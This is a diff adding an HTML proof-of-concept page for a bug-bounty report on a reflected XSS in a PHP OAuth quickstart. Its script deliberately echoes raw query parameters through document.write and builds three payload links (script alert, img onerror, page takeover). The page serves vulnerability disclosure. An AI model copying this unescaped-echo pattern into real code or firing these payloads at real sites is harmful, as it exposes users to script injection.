@@ -1,0 +1,142 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Pinterest API quickstart (PoC replica)</title>
+<style>
+  :root { color-scheme: light; }
+  * { box-sizing: border-box; }
+  body {
+    font-family: -apple-system, "Segoe UI", Roboto, Arial, sans-serif;
+    margin: 0; padding: 0;
+    background: #f6f7f9; color: #211922;
+    font-size: clamp(15px, 2.5vw, 16px);
+    line-height: 1.55;
+  }
+  .wrap { max-width: 860px; margin: 0 auto; padding: clamp(12px, 3vw, 28px); }
+  .disclaimer {
+    background: #fff3cd; border: 1px solid #e0c36a; border-left: 6px solid #d9a406;
+    border-radius: 8px; padding: 12px 16px; margin: 16px 0;
+    font-size: clamp(13px, 2.2vw, 14px);
+  }
+  .disclaimer b { color: #7a5b00; }
+  h1 { font-size: clamp(1.5rem, 5vw, 2.1rem); margin: 0.4em 0; }
+  h2 { font-size: clamp(1.2rem, 4vw, 1.5rem); margin-top: 1.2em; }
+  .card {
+    background: #fff; border: 1px solid #e2e4e8; border-radius: 10px;
+    padding: clamp(12px, 3vw, 20px); margin: 14px 0;
+    overflow-wrap: anywhere;
+  }
+  code, pre {
+    font-family: ui-monospace, SFMono-Regular, Menlo, Consolas, monospace;
+    background: #f0f1f3; border-radius: 5px; padding: 1px 5px;
+    overflow-wrap: anywhere; word-break: break-all;
+  }
+  pre { padding: 10px 12px; overflow-x: auto; }
+  .poclink {
+    display: block; background: #111; color: #7CFC00;
+    padding: 10px 12px; border-radius: 7px; margin: 10px 0;
+    font-family: ui-monospace, Menlo, Consolas, monospace;
+    font-size: clamp(11px, 2.4vw, 13px);
+    overflow-wrap: anywhere; word-break: break-all;
+  }
+  .button {
+    background: #e60023; color: #fff; border: 0; border-radius: 6px;
+    padding: 9px 18px; font-size: 15px; cursor: pointer; margin: 6px 0;
+  }
+  .badge {
+    display: inline-block; background: #e60023; color: #fff;
+    border-radius: 999px; padding: 2px 12px; font-size: 13px; font-weight: 600;
+  }
+  .muted { color: #6b6f76; font-size: 14px; }
+  a { color: #0074e8; }
+</style>
+</head>
+<body>
+<div class="wrap">
+  <div class="disclaimer">
+    <b>STATIC REPLICA &mdash; public live PoC.</b>
+    This page reproduces, byte-for-byte in behavior, the verified server-side
+    reflected XSS in <code>pinterest/api-quickstart</code>,
+    <code>php/index.php</code> lines <b>69</b> (<code>echo $_GET['code']</code>)
+    and <b>105</b> (<code>echo $_GET['state']</code>, state-mismatch branch).
+    The real bug is server-side PHP emitting raw attacker input; a static host
+    cannot run PHP, so this replica re-executes the <em>exact same echo
+    semantics</em> client-side (raw query param &rarr; raw HTML via
+    <code>document.write</code>). Verified on the real file with a real PHP
+    interpreter on 2026-12-24 (alert dialog captured &mdash; see
+    <code>dialog-status.txt</code> in the report evidence).
+  </div>
+
+  <h1>Pinterest API quickstart <span class="badge">OAuth demo</span></h1>
+  <p class="muted">Mirror of <code>api-quickstart/php/index.php</code> (master, 260 lines) &mdash; replica prepared for the Bugcrowd report <em>&ldquo;Reflected XSS in official OAuth PHP quickstart (unescaped echo of <code>code</code> and <code>state</code>)&rdquo;</em>.</p>
+
+  <div id="mirror"></div>
+
+  <noscript><div class="card">JavaScript is required to simulate the server-side echo.</div></noscript>
+</div>
+
+<script>
+/* ---- Faithful replica of php/index.php echo semantics ----
+ * PHP semantics: query params arrive URL-DECODED; values are echoed RAW
+ * into the HTML stream, so the browser parses attacker markup.
+ * Replicated here with URLSearchParams (decodes) + document.write (raw).
+ */
+(function () {
+  var qs = new URLSearchParams(location.search);
+  var code = qs.get('code');
+  var state = qs.get('state');
+  /* L76/L80: expected_state comes from $_SESSION['oauth_state'].
+   * Static replica has no session: fixed demo session value. */
+  var session_state = 'demo_session_state_9f4e2c7a';
+  var W = function (s) { document.write(s); };
+
+  if (code !== null) {
+    /* ---- Callback branch: php/index.php L54-L114 ---- */
+    W('<h2>Callback</h2>');
+    W('<div class="card"><p>This page is the callback from the OAuth 2.0 authorization page. It should be displayed when following the demo without automatic redirect or if there is some sort of error.</p>');
+    W('<p>The way that this page knows that this is the callback is because the GET request for this page has a code parameter. You can see this code in the address bar of the browser.</p>');
+    /* L68-69:  The code (which should normally be kept secret) is:
+                <?php echo $_GET['code'] ?>      <-- RAW, unescaped */
+    W('<p>The code (which should normally be kept secret) is:<br>');
+    W(code);                 /* === L69 raw echo === */
+    W('</p>');
+
+    /* L73: str_starts_with($_GET['state'], 'auto_redirect_') */
+    var expected_state = (state !== null && state.indexOf('auto_redirect_') === 0)
+      ? 'auto_redirect_' + session_state   /* L76 */
+      : session_state;                     /* L80 */
+
+    /* L90: if ($_GET['state'] == $expected_state) */
+    if (state === expected_state) {
+      /* L92-95 */
+      W('<p>The state parameter in the request matches the state in the session, so the request is valid. This state is currently: ' + expected_state + '</p>');
+    } else {
+      /* L97-113: mismatch branch — L104-105 RAW echoes */
+      W('<p><b>Security Issue: The state in the request does not match the state in the session.</b><br/>');
+      W('Expected: ' + expected_state + '<br/>');   /* === L104 === */
+      W('Actual: ' + state + '<br/></p>');          /* === L105 RAW echo === */
+      W('<p>To recover from this problem, you can click this button to start over:</p>');
+      W('<p><a href="/"><input class="button" type="Submit" value="Start Over"></a></p>');
+    }
+  } else {
+    /* ---- Intro page (no code param): usage + pre-built PoC links ---- */
+    var base = location.origin + location.pathname;
+    var v1 = '?code=' + encodeURIComponent('<script>alert("XSS PWNED - pinterest/api-quickstart php/index.php L69")<\/script>');
+    var v2 = '?code=abc&state=' + encodeURIComponent('<img src=x onerror=alert("XSS PWNED - L105 state-mismatch branch")>');
+    var v3 = '?code=' + encodeURIComponent('<script>document.body.style.background=\'#ff0033\';document.body.innerHTML=\'<h1>&#9889; XSS EXECUTED &#9889; on \'+document.domain+\'</h1>\';document.title=\'PWNED-XSS\';<\/script>');
+    W('<div class="card"><h2>Live PoC links (click one)</h2>');
+    W('<p><b>Vector 1 &mdash; L69 <code>echo $_GET[\'code\']</code> (unconditional):</b>');
+    W('<a class="poclink" id="l1" href="' + base + v1 + '"></a>');
+    W('<p><b>Vector 2 &mdash; L105 <code>echo $_GET[\'state\']</code> (state-mismatch failure branch):</b>');
+    W('<a class="poclink" id="l2" href="' + base + v2 + '"></a>');
+    W('<p><b>Vector 3 &mdash; page takeover (visual impact):</b>');
+    W('<a class="poclink" id="l3" href="' + base + v3 + '"></a>');
+    W('</div>');
+    ['l1','l2','l3'].forEach(function(id){ document.getElementById(id).textContent = document.getElementById(id).href; });
+  }
+})();
+</script>
+</body>
+</html>
